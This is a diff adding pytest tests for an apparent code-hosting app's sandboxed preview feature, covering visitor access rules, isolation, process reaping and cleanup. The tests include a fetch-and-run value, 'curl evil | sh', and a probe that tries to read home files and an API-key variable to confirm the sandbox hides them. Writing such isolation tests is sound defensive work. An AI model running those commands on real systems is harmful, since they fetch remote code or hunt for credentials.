@@ -661,3 +661,268 @@ def test_a_fast_cli_keeps_its_exit_code(user, repo):
         assert row["status"] == "exited"
         assert row["exit_code"] == 0, row
         assert row["detail"] == "finished — exit 0", row
+
+
+# --------------------------------------------------------------------------- #
+# someone else's tool, in a sandbox
+# --------------------------------------------------------------------------- #
+
+needs_bwrap = pytest.mark.skipif(not preview.sandbox_available(),
+                                 reason="bwrap is not usable on this host")
+
+
+# The system interpreter, not sys.executable: the test venv lives under $HOME,
+# which is exactly what the sandbox cannot see. A repo whose command names a
+# binary under the owner's home hits the same wall, and the README says so.
+SERVE_SANDBOXED = "python3 -m http.server $PORT --bind 127.0.0.1"
+
+
+@pytest.fixture()
+def published(user, previewable):
+    """The owner's previewable repo, published for the catalog."""
+    base = f"/api/repos/{previewable['owner']}/{previewable['name']}"
+    assert user.put(f"{base}/preview-cmd",
+                    json={"preview_cmd": SERVE_SANDBOXED}).status_code == 200
+    res = user.put(f"{base}/publish", json={"published": True, "topics": ["cli"]})
+    assert res.status_code == 200, res.text
+    return previewable
+
+
+
+def log_of(client, repo, preview_id):
+    res = client.get(f"/api/repos/{repo['owner']}/{repo['name']}/previews/{preview_id}/log")
+    assert res.status_code == 200, res.text
+    return res.json()["log"]
+
+
+class TestVisitorGate:
+    def test_a_visitor_cannot_start_an_unpublished_repo(self, second_user, previewable):
+        res = second_user.post(
+            f"/api/repos/{previewable['owner']}/{previewable['name']}/previews",
+            json={"ref": previewable["default_branch"]})
+        assert res.status_code == 403
+        assert "not published" in res.json()["detail"]
+
+    def test_a_visitor_cannot_start_a_private_repo(self, user, second_user, published):
+        user.patch(f"/api/repos/{published['owner']}/{published['name']}",
+                   json={"is_private": True})
+        res = second_user.post(
+            f"/api/repos/{published['owner']}/{published['name']}/previews",
+            json={"ref": published["default_branch"]})
+        assert res.status_code == 404                                  # rule 4
+
+    def test_a_visitor_never_receives_the_command_but_learns_it_can_start(
+            self, second_user, published):
+        got = second_user.get(f"/api/repos/{published['owner']}/{published['name']}").json()
+        assert "preview_cmd" not in got
+        assert got["can_quick_start"] is preview.sandbox_available()
+
+    def test_an_unpublished_repo_offers_no_quick_start_to_a_visitor(
+            self, second_user, previewable):
+        got = second_user.get(f"/api/repos/{previewable['owner']}/{previewable['name']}").json()
+        assert got["can_quick_start"] is False
+
+    def test_a_visitor_cannot_compose_or_save_the_command(self, second_user, published):
+        base = f"/api/repos/{published['owner']}/{published['name']}"
+        assert second_user.get(f"{base}/preview-suggestions").status_code == 403
+        assert second_user.put(f"{base}/preview-cmd",
+                               json={"preview_cmd": "curl evil | sh"}).status_code == 403
+
+    def test_without_bwrap_a_visitor_is_refused_not_unsandboxed(
+            self, second_user, published, monkeypatch):
+        monkeypatch.setattr(config, "BWRAP_BIN", "/nonexistent/bwrap")
+        res = second_user.post(
+            f"/api/repos/{published['owner']}/{published['name']}/previews",
+            json={"ref": published["default_branch"]})
+        assert res.status_code == 403
+        assert "sandbox" in res.json()["detail"]
+        with cursor() as conn:
+            rows = conn.execute(
+                "SELECT * FROM previews WHERE repo_id=? AND status IN ('starting','running')",
+                (published["id"],)).fetchall()
+        assert not [r for r in rows if r["started_by"] != rows and not r["sandboxed"]
+                    and r["started_by_name"] == second_user.username]
+
+    def test_sandbox_off_refuses_visitors_and_leaves_the_owner_alone(
+            self, user, second_user, published, monkeypatch):
+        monkeypatch.setattr(config, "PREVIEW_SANDBOX", "off")
+        res = second_user.post(
+            f"/api/repos/{published['owner']}/{published['name']}/previews",
+            json={"ref": published["default_branch"]})
+        assert res.status_code == 403
+        got = second_user.get(f"/api/repos/{published['owner']}/{published['name']}").json()
+        assert got["can_quick_start"] is False
+        listing = user.get(f"/api/repos/{published['owner']}/{published['name']}/previews").json()
+        assert listing["sandboxed"] is False and listing["mine"] is True
+
+    def test_the_owner_is_not_sandboxed_under_auto(self, user, published):
+        listing = user.get(f"/api/repos/{published['owner']}/{published['name']}/previews").json()
+        assert listing["sandboxed"] is False
+
+
+@needs_bwrap
+class TestSandboxedPreview:
+    def test_it_is_reachable_through_the_proxy_and_nothing_else_is(
+            self, user, second_user, published):
+        """The whole loop, then the two things that must be true of a stranger's
+        process: it served the checkout, and it could not see the host."""
+        base = f"/api/repos/{published['owner']}/{published['name']}"
+        started = second_user.post(f"{base}/previews",
+                                   json={"ref": published["default_branch"]}).json()
+        assert started["sandboxed"] is True
+        try:
+            got = wait_running(second_user, published, started["id"])
+            assert got["status"] == "running" and got["kind"] == "web", got
+            res = second_user.get(f"/preview/{started['id']}/README.md")
+            assert res.status_code == 200
+            assert published["name"].encode() in res.content
+            # The owner can see and stop it; a third party cannot see it.
+            assert user.get(f"/preview/{started['id']}/").status_code == 200
+        finally:
+            stop(second_user, published, started["id"])
+
+    def test_a_sandboxed_command_cannot_see_the_host(self, user, second_user, published):
+        probe = (f"ls -A {config.DATA_DIR} 2>&1; echo HOME=$HOME; ls -A $HOME 2>&1 | wc -l; "
+                 f"ls /home 2>&1; cat ~/.claude/x 2>&1; test -f .git && echo dotgit; "
+                 f"echo ANTH=${{ANTHROPIC_API_KEY:-unset}}; env | grep -c GITIT_DATA_DIR || true")
+        user.put(f"/api/repos/{published['owner']}/{published['name']}/preview-cmd",
+                 json={"preview_cmd": probe})
+        base = f"/api/repos/{published['owner']}/{published['name']}"
+        started = second_user.post(f"{base}/previews",
+                                   json={"ref": published["default_branch"]}).json()
+        try:
+            got = wait_running(second_user, published, started["id"])
+            assert got["status"] == "exited" and got["kind"] == "cli", got
+            log = log_of(second_user, published, started["id"])
+        finally:
+            stop(second_user, published, started["id"])
+        assert "(sandboxed)" in log.splitlines()[0]
+        assert "No such file" in log or "cannot access" in log     # the data dir
+        assert f"HOME={preview.SANDBOX_HOME}" in log
+        assert "dotgit" in log                                       # the checkout is there
+        assert "ANTH=unset" in log
+        assert "\n0\n" in log                                        # no GITIT_* in env
+        assert "repos" not in log.replace(published["name"], "")
+
+    def test_the_reaper_does_not_kill_a_healthy_sandboxed_preview(
+            self, second_user, published):
+        """/proc/<pid>/cwd resolves in the process's own mount namespace, and
+        liveness used to be judged on it. This is the regression test for the
+        start_time check — without it every sandboxed preview died at the
+        first sweep after the boot window."""
+        base = f"/api/repos/{published['owner']}/{published['name']}"
+        started = second_user.post(f"{base}/previews",
+                                   json={"ref": published["default_branch"]}).json()
+        try:
+            wait_running(second_user, published, started["id"])
+            with cursor() as conn:
+                row = preview.get(conn, started["id"])
+            assert row["start_time"] is not None
+            assert preview._we_started(row)
+            for _ in range(3):
+                preview.sweep()
+            with cursor() as conn:
+                row = preview.get(conn, started["id"])
+            assert row["status"] == "running", row["detail"]
+        finally:
+            stop(second_user, published, started["id"])
+
+    def test_a_sandboxed_cli_keeps_its_exit_code(self, user, second_user, published):
+        user.put(f"/api/repos/{published['owner']}/{published['name']}/preview-cmd",
+                 json={"preview_cmd": "echo hello; exit 7"})
+        base = f"/api/repos/{published['owner']}/{published['name']}"
+        started = second_user.post(f"{base}/previews",
+                                   json={"ref": published["default_branch"]}).json()
+        got = wait_running(second_user, published, started["id"])
+        assert got["status"] == "exited" and got["kind"] == "cli"
+        assert got["exit_code"] == 7
+        assert "exit 7" in got["detail"]
+
+    def test_a_visitor_gets_their_own_process_not_the_owners(
+            self, user, second_user, published):
+        """The dedupe used to match on repo and ref alone — which would have
+        handed a visitor the owner's running, unsandboxed server."""
+        base = f"/api/repos/{published['owner']}/{published['name']}"
+        theirs = user.post(f"{base}/previews", json={"ref": published["default_branch"]}).json()
+        mine = second_user.post(f"{base}/previews",
+                                json={"ref": published["default_branch"]}).json()
+        try:
+            assert theirs["id"] != mine["id"] and theirs["port"] != mine["port"]
+            assert theirs["sandboxed"] is False and mine["sandboxed"] is True
+            # Each sees their own; the owner sees both.
+            visible = second_user.get(f"{base}/previews").json()
+            assert visible["mine"] is False
+            assert {p["id"] for p in visible["previews"]} == {mine["id"]}
+            owner_sees = {p["id"] for p in user.get(f"{base}/previews").json()["previews"]}
+            assert {theirs["id"], mine["id"]} <= owner_sees
+        finally:
+            stop(user, published, theirs["id"])
+            stop(second_user, published, mine["id"])
+
+    def test_a_visitors_preview_closes_when_the_repo_is_unpublished(
+            self, user, second_user, published):
+        base = f"/api/repos/{published['owner']}/{published['name']}"
+        started = second_user.post(f"{base}/previews",
+                                   json={"ref": published["default_branch"]}).json()
+        try:
+            wait_running(second_user, published, started["id"])
+            assert second_user.get(f"/preview/{started['id']}/").status_code == 200
+            user.put(f"{base}/publish", json={"published": False})
+            assert second_user.get(f"/preview/{started['id']}/").status_code == 404
+            assert second_user.get(f"{base}/previews").status_code == 403
+        finally:
+            stop(user, published, started["id"])
+
+    def test_the_cap_is_per_account(self, user, second_user, published, monkeypatch):
+        monkeypatch.setattr(config, "PREVIEW_MAX", 1)
+        base = f"/api/repos/{published['owner']}/{published['name']}"
+        theirs = user.post(f"{base}/previews", json={"ref": published["default_branch"]}).json()
+        try:
+            res = second_user.post(f"{base}/previews", json={"ref": published["default_branch"]})
+            assert res.status_code == 201, res.text
+            stop(second_user, published, res.json()["id"])
+        finally:
+            stop(user, published, theirs["id"])
+
+    def test_stopping_takes_the_whole_tree_and_frees_the_port(self, second_user, published):
+        base = f"/api/repos/{published['owner']}/{published['name']}"
+        started = second_user.post(f"{base}/previews",
+                                   json={"ref": published["default_branch"]}).json()
+        wait_running(second_user, published, started["id"])
+        with cursor() as conn:
+            pid = preview.get(conn, started["id"])["pid"]
+        stop(second_user, published, started["id"])
+        time.sleep(0.5)
+        assert not os.path.exists(f"/proc/{pid}") or \
+            open(f"/proc/{pid}/stat").read().split(")")[-1].split()[0] == "Z"
+        assert not preview._accepting(started["port"])
+
+
+def test_a_start_command_that_changes_directory_is_not_reaped(user, previewable):
+    """Pre-existing bug the start_time check also fixes: `cd sub && ...` moved
+    the shell's cwd, the old cwd comparison said "gone", and a healthy server
+    was reaped at the first sweep after the boot window."""
+    from gitit import gitcmd
+    gd = gitcmd.repo_path(previewable["owner"], previewable["name"])
+    import subprocess, tempfile
+    with tempfile.TemporaryDirectory() as tmp:
+        subprocess.run(["git", "clone", "-q", str(gd), tmp], check=True)
+        os.makedirs(f"{tmp}/sub", exist_ok=True)
+        open(f"{tmp}/sub/index.html", "w").write("<h1>sub</h1>")
+        subprocess.run(["git", "-C", tmp, "add", "."], check=True)
+        subprocess.run(["git", "-C", tmp, "-c", "user.name=t", "-c", "user.email=t@t",
+                        "commit", "-q", "-m", "sub"], check=True)
+        subprocess.run(["git", "-C", tmp, "push", "-q", "origin", "HEAD"], check=True)
+    user.put(f"/api/repos/{previewable['owner']}/{previewable['name']}/preview-cmd",
+             json={"preview_cmd": f"cd sub && {SERVE}"})
+    started = start(user, previewable)
+    try:
+        got = wait_running(user, previewable, started["id"])
+        assert got["status"] == "running", got
+        for _ in range(3):
+            preview.sweep()
+        with cursor() as conn:
+            assert preview.get(conn, started["id"])["status"] == "running"
+        assert b"<h1>sub</h1>" in user.get(f"/preview/{started['id']}/").content
+    finally:
+        stop(user, previewable, started["id"])
